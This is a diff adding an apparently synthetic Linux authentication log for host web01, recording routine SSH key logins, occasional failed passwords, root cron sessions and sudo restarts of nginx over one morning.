@@ -1,0 +1,672 @@
+Nov  3 08:01:13 web01 sshd[22329]: Accepted publickey for alice from 10.0.4.37 port 41582 ssh2: RSA SHA256:abc174
+Nov  3 08:01:14 web01 sshd[22329]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 08:01:30 web01 sshd[17627]: Accepted publickey for deploy from 10.0.4.21 port 47035 ssh2: RSA SHA256:abc138
+Nov  3 08:01:31 web01 sshd[17627]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 08:01:47 web01 CRON[19056]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:01:48 web01 CRON[14910]: pam_unix(cron:session): session closed for user root
+Nov  3 08:03:07 web01 sshd[8315]: Accepted publickey for deploy from 10.0.4.21 port 60664 ssh2: RSA SHA256:abc742
+Nov  3 08:03:08 web01 sshd[8315]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 08:03:19 web01 systemd-logind[8244]: Removed session 506.
+Nov  3 08:03:39 web01 sshd[14734]: Accepted publickey for alice from 10.0.4.37 port 44726 ssh2: RSA SHA256:abc653
+Nov  3 08:03:40 web01 sshd[14734]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 08:04:08 web01 sudo[4376]:    deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 08:05:00 web01 sudo[4192]:    deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 08:05:12 web01 CRON[21283]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:05:13 web01 CRON[7748]: pam_unix(cron:session): session closed for user root
+Nov  3 08:05:58 web01 CRON[16256]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:05:59 web01 CRON[20187]: pam_unix(cron:session): session closed for user root
+Nov  3 08:06:27 web01 systemd-logind[23904]: Removed session 354.
+Nov  3 08:07:39 web01 systemd-logind[17223]: Removed session 407.
+Nov  3 08:09:01 web01 systemd-logind[3398]: Removed session 394.
+Nov  3 08:10:08 web01 sshd[25809]: Accepted publickey for bob from 10.0.4.21 port 51208 ssh2: RSA SHA256:abc255
+Nov  3 08:10:09 web01 sshd[25809]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 08:11:25 web01 CRON[19776]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:11:26 web01 CRON[26857]: pam_unix(cron:session): session closed for user root
+Nov  3 08:12:15 web01 systemd-logind[20476]: Removed session 811.
+Nov  3 08:12:31 web01 CRON[9845]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:12:32 web01 CRON[16535]: pam_unix(cron:session): session closed for user root
+Nov  3 08:13:16 web01 sshd[22205]: Failed password for alice from 10.0.4.21 port 63958 ssh2
+Nov  3 08:13:57 web01 sudo[24482]:    deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 08:14:04 web01 CRON[16128]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:14:05 web01 CRON[12647]: pam_unix(cron:session): session closed for user root
+Nov  3 08:14:46 web01 sshd[2931]: Accepted publickey for alice from 10.0.4.37 port 47150 ssh2: RSA SHA256:abc886
+Nov  3 08:14:47 web01 sshd[2931]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 08:15:13 web01 sshd[13810]: Accepted publickey for alice from 10.0.4.37 port 56269 ssh2: RSA SHA256:abc182
+Nov  3 08:15:14 web01 sshd[13810]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 08:15:36 web01 CRON[27846]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:15:37 web01 CRON[15107]: pam_unix(cron:session): session closed for user root
+Nov  3 08:16:27 web01 systemd-logind[23371]: Removed session 525.
+Nov  3 08:16:54 web01 systemd-logind[5957]: Removed session 184.
+Nov  3 08:17:32 web01 sshd[16891]: Accepted publickey for alice from 10.0.4.21 port 59304 ssh2: RSA SHA256:abc286
+Nov  3 08:17:33 web01 sshd[16891]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 08:18:50 web01 sshd[18517]: Accepted publickey for alice from 10.0.4.37 port 52099 ssh2: RSA SHA256:abc724
+Nov  3 08:18:51 web01 sshd[18517]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 08:20:19 web01 sshd[29154]: Accepted publickey for alice from 10.0.4.52 port 56891 ssh2: RSA SHA256:abc732
+Nov  3 08:20:20 web01 sshd[29154]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 08:21:36 web01 sshd[13857]: Failed password for alice from 10.0.4.37 port 62301 ssh2
+Nov  3 08:22:42 web01 CRON[21784]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:22:43 web01 CRON[14121]: pam_unix(cron:session): session closed for user root
+Nov  3 08:23:31 web01 sshd[15438]: Accepted publickey for alice from 10.0.4.21 port 45318 ssh2: RSA SHA256:abc212
+Nov  3 08:23:32 web01 sshd[15438]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 08:24:49 web01 sudo[5956]:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 08:24:57 web01 CRON[3304]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:24:58 web01 CRON[29650]: pam_unix(cron:session): session closed for user root
+Nov  3 08:26:20 web01 sshd[21788]: Accepted publickey for bob from 10.0.4.21 port 48265 ssh2: RSA SHA256:abc455
+Nov  3 08:26:21 web01 sshd[21788]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 08:27:28 web01 CRON[16269]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:27:29 web01 CRON[16741]: pam_unix(cron:session): session closed for user root
+Nov  3 08:27:47 web01 CRON[25565]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:27:48 web01 CRON[12227]: pam_unix(cron:session): session closed for user root
+Nov  3 08:28:59 web01 systemd-logind[1756]: Removed session 265.
+Nov  3 08:29:07 web01 sshd[5803]: Accepted publickey for deploy from 10.0.4.37 port 62612 ssh2: RSA SHA256:abc656
+Nov  3 08:29:08 web01 sshd[5803]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 08:29:24 web01 systemd-logind[23812]: Removed session 984.
+Nov  3 08:30:14 web01 systemd-logind[26294]: Removed session 271.
+Nov  3 08:31:37 web01 sshd[11802]: Accepted publickey for deploy from 10.0.4.52 port 60854 ssh2: RSA SHA256:abc328
+Nov  3 08:31:38 web01 sshd[11802]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 08:32:34 web01 systemd-logind[25244]: Removed session 937.
+Nov  3 08:33:24 web01 systemd-logind[24953]: Removed session 604.
+Nov  3 08:34:46 web01 sshd[16474]: Accepted publickey for alice from 10.0.4.37 port 48492 ssh2: RSA SHA256:abc298
+Nov  3 08:34:47 web01 sshd[16474]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 08:35:38 web01 systemd-logind[3639]: Removed session 457.
+Nov  3 08:36:44 web01 sshd[7445]: Accepted publickey for alice from 10.0.4.37 port 51066 ssh2: RSA SHA256:abc309
+Nov  3 08:36:45 web01 sshd[7445]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 08:37:51 web01 sudo[22396]:    deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 08:38:45 web01 sshd[28349]: Accepted publickey for deploy from 10.0.4.21 port 61646 ssh2: RSA SHA256:abc222
+Nov  3 08:38:46 web01 sshd[28349]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 08:39:46 web01 systemd-logind[26858]: Removed session 282.
+Nov  3 08:40:41 web01 sudo[16176]:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 08:41:06 web01 CRON[6570]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:41:07 web01 CRON[5162]: pam_unix(cron:session): session closed for user root
+Nov  3 08:42:30 web01 sshd[27427]: Accepted publickey for deploy from 10.0.4.37 port 61491 ssh2: RSA SHA256:abc249
+Nov  3 08:42:31 web01 sshd[27427]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 08:42:55 web01 systemd-logind[18978]: Removed session 458.
+Nov  3 08:44:23 web01 CRON[4367]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:44:24 web01 CRON[18255]: pam_unix(cron:session): session closed for user root
+Nov  3 08:44:53 web01 systemd-logind[28071]: Removed session 992.
+Nov  3 08:45:35 web01 systemd-logind[17422]: Removed session 317.
+Nov  3 08:45:56 web01 sshd[9498]: Accepted publickey for deploy from 10.0.4.37 port 57837 ssh2: RSA SHA256:abc529
+Nov  3 08:45:57 web01 sshd[9498]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 08:47:08 web01 sshd[16013]: Accepted publickey for deploy from 10.0.4.37 port 61707 ssh2: RSA SHA256:abc697
+Nov  3 08:47:09 web01 sshd[16013]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 08:48:22 web01 CRON[5975]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:48:23 web01 CRON[18154]: pam_unix(cron:session): session closed for user root
+Nov  3 08:49:45 web01 CRON[1128]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:49:46 web01 CRON[26429]: pam_unix(cron:session): session closed for user root
+Nov  3 08:51:10 web01 systemd-logind[24763]: Removed session 584.
+Nov  3 08:52:26 web01 sshd[23358]: Accepted publickey for alice from 10.0.4.37 port 56985 ssh2: RSA SHA256:abc643
+Nov  3 08:52:27 web01 sshd[23358]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 08:52:39 web01 CRON[9142]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:52:40 web01 CRON[7268]: pam_unix(cron:session): session closed for user root
+Nov  3 08:52:53 web01 sshd[15816]: Accepted publickey for alice from 10.0.4.52 port 58406 ssh2: RSA SHA256:abc128
+Nov  3 08:52:54 web01 sshd[15816]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 08:54:16 web01 CRON[17782]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:54:17 web01 CRON[7534]: pam_unix(cron:session): session closed for user root
+Nov  3 08:55:23 web01 sshd[17638]: Failed password for bob from 10.0.4.52 port 57474 ssh2
+Nov  3 08:56:01 web01 systemd-logind[19334]: Removed session 997.
+Nov  3 08:56:59 web01 systemd-logind[4985]: Removed session 240.
+Nov  3 08:58:29 web01 CRON[8885]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 08:58:30 web01 CRON[15035]: pam_unix(cron:session): session closed for user root
+Nov  3 08:58:54 web01 sshd[26688]: Accepted publickey for deploy from 10.0.4.37 port 44009 ssh2: RSA SHA256:abc895
+Nov  3 08:58:55 web01 sshd[26688]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 08:59:18 web01 systemd-logind[9293]: Removed session 474.
+Nov  3 08:59:35 web01 systemd-logind[14050]: Removed session 864.
+Nov  3 09:00:08 web01 systemd-logind[6290]: Removed session 952.
+Nov  3 09:01:06 web01 sshd[7414]: Failed password for deploy from 10.0.4.37 port 51112 ssh2
+Nov  3 09:01:57 web01 CRON[1638]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 09:01:58 web01 CRON[12074]: pam_unix(cron:session): session closed for user root
+Nov  3 09:02:05 web01 sudo[13594]:    bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 09:02:39 web01 sshd[17785]: Accepted publickey for deploy from 10.0.4.37 port 42106 ssh2: RSA SHA256:abc215
+Nov  3 09:02:40 web01 sshd[17785]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 09:03:19 web01 systemd-logind[2297]: Removed session 371.
+Nov  3 09:03:40 web01 systemd-logind[27862]: Removed session 873.
+Nov  3 09:04:36 web01 CRON[5894]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 09:04:37 web01 CRON[18583]: pam_unix(cron:session): session closed for user root
+Nov  3 09:05:23 web01 systemd-logind[3931]: Removed session 817.
+Nov  3 09:05:30 web01 sshd[14936]: Accepted publickey for deploy from 10.0.4.21 port 42372 ssh2: RSA SHA256:abc375
+Nov  3 09:05:31 web01 sshd[14936]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 09:06:53 web01 sudo[29056]:    bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 09:08:08 web01 sshd[15869]: Accepted publickey for bob from 10.0.4.21 port 40378 ssh2: RSA SHA256:abc447
+Nov  3 09:08:09 web01 sshd[15869]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 09:08:30 web01 CRON[2415]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 09:08:31 web01 CRON[18265]: pam_unix(cron:session): session closed for user root
+Nov  3 09:08:42 web01 sshd[6935]: Failed password for alice from 10.0.4.21 port 48581 ssh2
+Nov  3 09:09:13 web01 sshd[10994]: Accepted publickey for bob from 10.0.4.52 port 57402 ssh2: RSA SHA256:abc877
+Nov  3 09:09:14 web01 sshd[10994]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 09:09:21 web01 sshd[6829]: Accepted publickey for deploy from 10.0.4.52 port 48864 ssh2: RSA SHA256:abc455
+Nov  3 09:09:22 web01 sshd[6829]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 09:10:31 web01 systemd-logind[19056]: Removed session 118.
+Nov  3 09:11:33 web01 systemd-logind[4482]: Removed session 351.
+Nov  3 09:12:41 web01 sshd[18888]: Failed password for deploy from 10.0.4.37 port 61512 ssh2
+Nov  3 09:13:13 web01 systemd-logind[8522]: Removed session 415.
+Nov  3 09:14:02 web01 sshd[21839]: Accepted publickey for deploy from 10.0.4.52 port 44578 ssh2: RSA SHA256:abc514
+Nov  3 09:14:03 web01 sshd[21839]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 09:15:28 web01 systemd-logind[25277]: Removed session 172.
+Nov  3 09:15:43 web01 systemd-logind[22798]: Removed session 156.
+Nov  3 09:17:04 web01 systemd-logind[8936]: Removed session 388.
+Nov  3 09:17:29 web01 sshd[9815]: Failed password for alice from 10.0.4.37 port 46073 ssh2
+Nov  3 09:18:16 web01 CRON[18926]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 09:18:17 web01 CRON[11601]: pam_unix(cron:session): session closed for user root
+Nov  3 09:19:04 web01 sshd[12684]: Accepted publickey for bob from 10.0.4.21 port 45995 ssh2: RSA SHA256:abc101
+Nov  3 09:19:05 web01 sshd[12684]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 09:20:14 web01 CRON[22496]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 09:20:15 web01 CRON[7585]: pam_unix(cron:session): session closed for user root
+Nov  3 09:21:11 web01 sshd[9656]: Accepted publickey for alice from 10.0.4.21 port 42941 ssh2: RSA SHA256:abc247
+Nov  3 09:21:12 web01 sshd[9656]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 09:21:55 web01 sudo[10969]:    bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 09:23:07 web01 sudo[28959]:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 09:24:28 web01 systemd-logind[13763]: Removed session 902.
+Nov  3 09:25:09 web01 systemd-logind[24729]: Removed session 253.
+Nov  3 09:26:19 web01 sudo[21556]:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 09:26:41 web01 CRON[18162]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 09:26:42 web01 CRON[25669]: pam_unix(cron:session): session closed for user root
+Nov  3 09:28:01 web01 CRON[27147]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 09:28:02 web01 CRON[24304]: pam_unix(cron:session): session closed for user root
+Nov  3 09:28:17 web01 sshd[2021]: Failed password for deploy from 10.0.4.52 port 47534 ssh2
+Nov  3 09:29:19 web01 sshd[4437]: Accepted publickey for deploy from 10.0.4.37 port 52341 ssh2: RSA SHA256:abc955
+Nov  3 09:29:20 web01 sshd[4437]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 09:30:45 web01 sudo[18414]:    deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 09:31:48 web01 sshd[27138]: Failed password for bob from 10.0.4.37 port 40108 ssh2
+Nov  3 09:32:01 web01 sshd[4012]: Accepted publickey for deploy from 10.0.4.52 port 61603 ssh2: RSA SHA256:abc638
+Nov  3 09:32:02 web01 sshd[4012]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 09:32:16 web01 systemd-logind[28726]: Removed session 928.
+Nov  3 09:33:19 web01 sshd[8560]: Accepted publickey for deploy from 10.0.4.21 port 64242 ssh2: RSA SHA256:abc765
+Nov  3 09:33:20 web01 sshd[8560]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 09:34:26 web01 CRON[23403]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 09:34:27 web01 CRON[10414]: pam_unix(cron:session): session closed for user root
+Nov  3 09:34:57 web01 systemd-logind[3538]: Removed session 758.
+Nov  3 09:36:25 web01 sudo[25353]:    bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 09:36:31 web01 sshd[16807]: Failed password for deploy from 10.0.4.52 port 44372 ssh2
+Nov  3 09:37:38 web01 sshd[4261]: Accepted publickey for bob from 10.0.4.52 port 62681 ssh2: RSA SHA256:abc322
+Nov  3 09:37:39 web01 sshd[4261]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 09:37:59 web01 sshd[16226]: Accepted publickey for deploy from 10.0.4.37 port 55266 ssh2: RSA SHA256:abc577
+Nov  3 09:38:00 web01 sshd[16226]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 09:38:15 web01 systemd-logind[16497]: Removed session 419.
+Nov  3 09:38:54 web01 sshd[27866]: Accepted publickey for bob from 10.0.4.21 port 56600 ssh2: RSA SHA256:abc560
+Nov  3 09:38:55 web01 sshd[27866]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 09:40:14 web01 CRON[3959]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 09:40:15 web01 CRON[5644]: pam_unix(cron:session): session closed for user root
+Nov  3 09:41:37 web01 systemd-logind[27876]: Removed session 235.
+Nov  3 09:42:28 web01 sudo[8581]:    bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 09:42:36 web01 CRON[6212]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 09:42:37 web01 CRON[1117]: pam_unix(cron:session): session closed for user root
+Nov  3 09:43:20 web01 systemd-logind[24828]: Removed session 515.
+Nov  3 09:44:07 web01 sshd[11357]: Accepted publickey for bob from 10.0.4.37 port 43961 ssh2: RSA SHA256:abc960
+Nov  3 09:44:08 web01 sshd[11357]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 09:44:14 web01 sshd[4933]: Accepted publickey for bob from 10.0.4.37 port 46414 ssh2: RSA SHA256:abc830
+Nov  3 09:44:15 web01 sshd[4933]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 09:44:28 web01 systemd-logind[13874]: Removed session 481.
+Nov  3 09:45:19 web01 CRON[15026]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 09:45:20 web01 CRON[25761]: pam_unix(cron:session): session closed for user root
+Nov  3 09:46:49 web01 sshd[4332]: Accepted publickey for alice from 10.0.4.37 port 41691 ssh2: RSA SHA256:abc954
+Nov  3 09:46:50 web01 sshd[4332]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 09:47:35 web01 sshd[9707]: Accepted publickey for alice from 10.0.4.21 port 54294 ssh2: RSA SHA256:abc623
+Nov  3 09:47:36 web01 sshd[9707]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 09:49:01 web01 sshd[29975]: Accepted publickey for bob from 10.0.4.37 port 40950 ssh2: RSA SHA256:abc931
+Nov  3 09:49:02 web01 sshd[29975]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 09:49:33 web01 CRON[24578]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 09:49:34 web01 CRON[3640]: pam_unix(cron:session): session closed for user root
+Nov  3 09:49:56 web01 sshd[15773]: Accepted publickey for deploy from 10.0.4.37 port 60149 ssh2: RSA SHA256:abc870
+Nov  3 09:49:57 web01 sshd[15773]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 09:50:08 web01 sudo[19025]:    bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 09:50:45 web01 sshd[12261]: Accepted publickey for bob from 10.0.4.37 port 49232 ssh2: RSA SHA256:abc404
+Nov  3 09:50:46 web01 sshd[12261]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 09:52:14 web01 systemd-logind[8820]: Removed session 515.
+Nov  3 09:53:41 web01 sshd[13922]: Accepted publickey for deploy from 10.0.4.52 port 43923 ssh2: RSA SHA256:abc271
+Nov  3 09:53:42 web01 sshd[13922]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 09:54:15 web01 sshd[27601]: Accepted publickey for alice from 10.0.4.52 port 56288 ssh2: RSA SHA256:abc663
+Nov  3 09:54:16 web01 sshd[27601]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 09:55:15 web01 CRON[5574]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 09:55:16 web01 CRON[18949]: pam_unix(cron:session): session closed for user root
+Nov  3 09:56:01 web01 sshd[12205]: Accepted publickey for alice from 10.0.4.21 port 58214 ssh2: RSA SHA256:abc193
+Nov  3 09:56:02 web01 sshd[12205]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 09:56:59 web01 sshd[7623]: Accepted publickey for bob from 10.0.4.52 port 40658 ssh2: RSA SHA256:abc867
+Nov  3 09:57:00 web01 sshd[7623]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 09:57:31 web01 CRON[13349]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 09:57:32 web01 CRON[9855]: pam_unix(cron:session): session closed for user root
+Nov  3 09:57:53 web01 sshd[10093]: Accepted publickey for alice from 10.0.4.37 port 58818 ssh2: RSA SHA256:abc468
+Nov  3 09:57:54 web01 sshd[10093]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 09:58:10 web01 sshd[9880]: Failed password for deploy from 10.0.4.52 port 47076 ssh2
+Nov  3 09:59:12 web01 systemd-logind[15150]: Removed session 761.
+Nov  3 10:00:11 web01 systemd-logind[24249]: Removed session 133.
+Nov  3 10:00:16 web01 systemd-logind[3396]: Removed session 601.
+Nov  3 10:01:18 web01 CRON[9141]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:01:19 web01 CRON[26660]: pam_unix(cron:session): session closed for user root
+Nov  3 10:02:46 web01 sshd[18116]: Accepted publickey for alice from 10.0.4.21 port 62350 ssh2: RSA SHA256:abc211
+Nov  3 10:02:47 web01 sshd[18116]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 10:02:57 web01 systemd-logind[1044]: Removed session 664.
+Nov  3 10:04:24 web01 systemd-logind[24429]: Removed session 138.
+Nov  3 10:05:24 web01 sshd[9250]: Accepted publickey for alice from 10.0.4.52 port 57309 ssh2: RSA SHA256:abc751
+Nov  3 10:05:25 web01 sshd[9250]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 10:06:08 web01 sshd[18184]: Failed password for alice from 10.0.4.21 port 42305 ssh2
+Nov  3 10:06:41 web01 systemd-logind[26902]: Removed session 367.
+Nov  3 10:07:24 web01 sudo[16095]:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 10:08:36 web01 sshd[28505]: Accepted publickey for bob from 10.0.4.52 port 47941 ssh2: RSA SHA256:abc586
+Nov  3 10:08:37 web01 sshd[28505]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 10:09:21 web01 sshd[14494]: Accepted publickey for alice from 10.0.4.21 port 63090 ssh2: RSA SHA256:abc765
+Nov  3 10:09:22 web01 sshd[14494]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 10:10:20 web01 sshd[29994]: Accepted publickey for alice from 10.0.4.37 port 62100 ssh2: RSA SHA256:abc762
+Nov  3 10:10:21 web01 sshd[29994]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 10:11:29 web01 sshd[14904]: Accepted publickey for alice from 10.0.4.52 port 52131 ssh2: RSA SHA256:abc332
+Nov  3 10:11:30 web01 sshd[14904]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 10:12:25 web01 sshd[14780]: Accepted publickey for bob from 10.0.4.52 port 51872 ssh2: RSA SHA256:abc798
+Nov  3 10:12:26 web01 sshd[14780]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 10:12:57 web01 sshd[28693]: Accepted publickey for bob from 10.0.4.52 port 56543 ssh2: RSA SHA256:abc169
+Nov  3 10:12:58 web01 sshd[28693]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 10:13:27 web01 CRON[8563]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:13:28 web01 CRON[16240]: pam_unix(cron:session): session closed for user root
+Nov  3 10:13:56 web01 sshd[21434]: Accepted publickey for bob from 10.0.4.21 port 56245 ssh2: RSA SHA256:abc724
+Nov  3 10:13:57 web01 sshd[21434]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 10:14:09 web01 systemd-logind[20490]: Removed session 781.
+Nov  3 10:14:32 web01 sshd[7977]: Accepted publickey for bob from 10.0.4.21 port 40774 ssh2: RSA SHA256:abc710
+Nov  3 10:14:33 web01 sshd[7977]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 10:15:01 web01 CRON[13888]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:15:02 web01 CRON[15733]: pam_unix(cron:session): session closed for user root
+Nov  3 10:15:17 web01 systemd-logind[6427]: Removed session 215.
+Nov  3 10:15:26 web01 sshd[18196]: Accepted publickey for alice from 10.0.4.52 port 64455 ssh2: RSA SHA256:abc578
+Nov  3 10:15:27 web01 sshd[18196]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 10:16:28 web01 sshd[28496]: Accepted publickey for deploy from 10.0.4.37 port 52251 ssh2: RSA SHA256:abc439
+Nov  3 10:16:29 web01 sshd[28496]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Nov  3 10:17:27 web01 sshd[10168]: Accepted publickey for alice from 10.0.4.21 port 42646 ssh2: RSA SHA256:abc459
+Nov  3 10:17:28 web01 sshd[10168]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 10:17:59 web01 systemd-logind[13456]: Removed session 877.
+Nov  3 10:18:15 web01 CRON[2614]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:18:16 web01 CRON[24109]: pam_unix(cron:session): session closed for user root
+Nov  3 10:19:18 web01 CRON[7325]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:19:19 web01 CRON[11594]: pam_unix(cron:session): session closed for user root
+Nov  3 10:20:44 web01 CRON[14461]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:20:45 web01 CRON[9126]: pam_unix(cron:session): session closed for user root
+Nov  3 10:20:54 web01 systemd-logind[16206]: Removed session 484.
+Nov  3 10:22:16 web01 sshd[7387]: Accepted publickey for alice from 10.0.4.37 port 64487 ssh2: RSA SHA256:abc164
+Nov  3 10:22:17 web01 sshd[7387]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  3 10:23:02 web01 sshd[21217]: Accepted publickey for bob from 10.0.4.37 port 41428 ssh2: RSA SHA256:abc368
+Nov  3 10:23:03 web01 sshd[21217]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 10:24:24 web01 systemd-logind[27399]: Removed session 838.
+Nov  3 10:24:58 web01 sudo[4514]:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  3 10:25:35 web01 CRON[15088]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:25:36 web01 CRON[27699]: pam_unix(cron:session): session closed for user root
+Nov  3 10:25:42 web01 CRON[27298]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 10:25:43 web01 CRON[25198]: pam_unix(cron:session): session closed for user root
